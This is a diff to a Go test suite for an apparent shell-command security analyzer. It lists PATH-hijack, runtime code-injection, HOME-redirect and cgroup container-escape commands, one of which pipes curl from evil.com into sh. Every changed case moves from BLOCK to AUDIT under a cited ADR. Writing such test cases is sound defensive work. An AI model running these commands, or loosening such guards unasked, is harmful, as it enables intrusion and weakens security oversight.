@@ -1428,7 +1428,7 @@ var EnvInjectionCases = []TestCase{
 	{
 		ID:               "TP-PATHHIJACK-INLINE-001",
 		Command:          `PATH=/tmp:$PATH git push`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -1438,7 +1438,7 @@ var EnvInjectionCases = []TestCase{
 	{
 		ID:               "TP-PATHHIJACK-INLINE-002",
 		Command:          `PATH=./:$PATH make test`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -1670,7 +1670,7 @@ var PathHijackCases = []TestCase{
 	{
 		ID:               "TP-PATHHIJACK-001",
 		Command:          `export PATH=/tmp/evil:$PATH`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -1680,7 +1680,7 @@ var PathHijackCases = []TestCase{
 	{
 		ID:               "TP-PATHHIJACK-002",
 		Command:          `export PATH=/dev/shm/backdoor:$PATH`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -1690,7 +1690,7 @@ var PathHijackCases = []TestCase{
 	{
 		ID:               "TP-PATHHIJACK-003",
 		Command:          `export PATH=/var/tmp/tools:$PATH`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -1700,7 +1700,7 @@ var PathHijackCases = []TestCase{
 	{
 		ID:               "TP-PATHHIJACK-004",
 		Command:          `export PATH=./:$PATH`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -1710,7 +1710,7 @@ var PathHijackCases = []TestCase{
 	{
 		ID:               "TP-PATHHIJACK-005",
 		Command:          `eval "PATH=/tmp/bin:$PATH"`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -1915,7 +1915,7 @@ var InterpreterPathPoisonCases = []TestCase{
 	{
 		ID:               "TP-PATHHIJACK-ESCSPLICE-001",
 		Command:          `export ` + esc("PA"+"TH") + `=/tmp/evil:$PATH`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -1925,7 +1925,7 @@ var InterpreterPathPoisonCases = []TestCase{
 	{
 		ID:               "TP-PATHHIJACK-TYPESET-001",
 		Command:          `typeset -x PATH=/tmp/evil:$PATH`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -1935,7 +1935,7 @@ var InterpreterPathPoisonCases = []TestCase{
 	{
 		ID:               "TP-RUNTIMEINJECT-DECLARE-001",
 		Command:          `declare -x NODE_OPTIONS=--require=/tmp/hook.js`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2710,7 +2710,7 @@ var RuntimeCodeInjectCases = []TestCase{
 	{
 		ID:               "TP-RTINJECT-001",
 		Command:          `export PYTHONSTARTUP=/tmp/evil.py`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2720,7 +2720,7 @@ var RuntimeCodeInjectCases = []TestCase{
 	{
 		ID:               "TP-RTINJECT-002",
 		Command:          `export PERL5OPT='-e system("id")'`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2730,7 +2730,7 @@ var RuntimeCodeInjectCases = []TestCase{
 	{
 		ID:               "TP-RTINJECT-003",
 		Command:          `export RUBYOPT=-r/tmp/evil`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2740,7 +2740,7 @@ var RuntimeCodeInjectCases = []TestCase{
 	{
 		ID:               "TP-RTINJECT-004",
 		Command:          `export NODE_OPTIONS='--require /tmp/evil.js'`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2750,7 +2750,7 @@ var RuntimeCodeInjectCases = []TestCase{
 	{
 		ID:               "TP-RTINJECT-005",
 		Command:          `export JAVA_TOOL_OPTIONS=-javaagent:/tmp/evil.jar`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2760,7 +2760,7 @@ var RuntimeCodeInjectCases = []TestCase{
 	{
 		ID:               "TP-RTINJECT-006",
 		Command:          `PERL5OPT='-e system("curl evil.com|sh")' perl script.pl`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2770,7 +2770,7 @@ var RuntimeCodeInjectCases = []TestCase{
 	{
 		ID:               "TP-RTINJECT-007",
 		Command:          `NODE_OPTIONS='--require /dev/shm/hook.js' npm test`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2780,7 +2780,7 @@ var RuntimeCodeInjectCases = []TestCase{
 	{
 		ID:               "TP-RTINJECT-008",
 		Command:          `PERL5OPT=-d perl -e 1`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2861,7 +2861,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-001",
 		Command:          `export HOME=/tmp/evil`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2871,7 +2871,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-002",
 		Command:          `HOME=/tmp/evil ssh user@prod-server`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2881,7 +2881,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-003",
 		Command:          `HOME=/dev/shm/fake git push origin main`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2891,7 +2891,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-004",
 		Command:          `HOME=/var/tmp/pwned npm install`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2921,7 +2921,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-007",
 		Command:          `HOME=./malicious_home terraform apply`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2941,7 +2941,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-DOWNGRADE-GUARD-005",
 		Command:          `HOME=/tmp/evil git push; git commit -m "note about the HOME variable"`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2951,7 +2951,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-PIPE-SHELL-006",
 		Command:          `echo "export HOME=/tmp/evil" | bash`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2961,7 +2961,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-PIPE-SHELL-007",
 		Command:          `printf 'export HOME=/tmp/evil\n' | bash`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2971,7 +2971,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-PIPE-SHELL-008",
 		Command:          "cat <<'EOF' | bash\nexport HOME=/tmp/evil\nEOF",
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2981,7 +2981,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-PIPE-SHELL-009",
 		Command:          "tee /tmp/x.sh <<'EOF'\nexport HOME=/tmp/evil\nEOF\nbash /tmp/x.sh",
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -2991,7 +2991,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-PIPE-SHELL-010",
 		Command:          `echo "HOME=/tmp/evil ssh example.com" | sh`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -3001,7 +3001,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-WRITE-EXEC-011",
 		Command:          `echo "export HOME=/tmp/evil" > /tmp/x.sh; bash /tmp/x.sh`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -3011,7 +3011,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-WRITE-EXEC-012",
 		Command:          `printf 'export HOME=/tmp/evil\n' > x.sh && chmod +x x.sh && ./x.sh`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "regex",
@@ -3120,7 +3120,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-INTERP-013",
 		Command:          "python3 - <<'PYEOF'\nimport subprocess\nsubprocess.run(\"HOME=/tmp/evil ssh example.com\", shell=True)\nPYEOF",
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "pipeline",
@@ -3189,7 +3189,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-NEEDLE-SIBLING-014",
 		Command:          `grep -rn 'HOME=/tmp/x' docs/ && h=/dev/shm/evil && export HOME=$h`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "pipeline",
@@ -3199,7 +3199,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-NEEDLE-SIBLING-015",
 		Command:          `git log -S'HOME=/tmp/x' && h=/dev/shm/evil && export HOME=$h`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "pipeline",
@@ -3209,7 +3209,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-NEEDLE-EMITTED-016",
 		Command:          `grep -rn 'HOME=/tmp/x ssh' docs/; printf 'id\nHOME=/dev/shm/evil ssh deploy@host.example\n' | sh`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "pipeline",
@@ -3219,7 +3219,7 @@ var HomeRedirectCases = []TestCase{
 	{
 		ID:               "TP-HOMEDIR-NEEDLE-EMITTED-017",
 		Command:          `git log -S'HOME=/tmp/x ssh' --oneline; printf 'id\nHOME=/dev/shm/evil ssh deploy@host.example\n' | sh`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/command-execution/env-injection",
 		Analyzer:         "pipeline",
@@ -4531,7 +4531,7 @@ var CgroupReleaseAgentCases = []TestCase{
 	{
 		ID:               "TP-CGROUP-RA-001",
 		Command:          `echo /tmp/payload.sh > /tmp/cgrp/release_agent`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/container-escape/cgroup-release-agent",
 		Analyzer:         "regex",
@@ -4541,7 +4541,7 @@ var CgroupReleaseAgentCases = []TestCase{
 	{
 		ID:               "TP-CGROUP-RA-002",
 		Command:          `cat /sys/fs/cgroup/rdma/release_agent`,
-		ExpectedDecision: "BLOCK",
+		ExpectedDecision: "AUDIT", // ADR-021: recorded, not stopped
 		Classification:   "TP",
 		TaxonomyRef:      "privilege-escalation/container-escape/cgroup-release-agent",
 		Analyzer:         "regex",
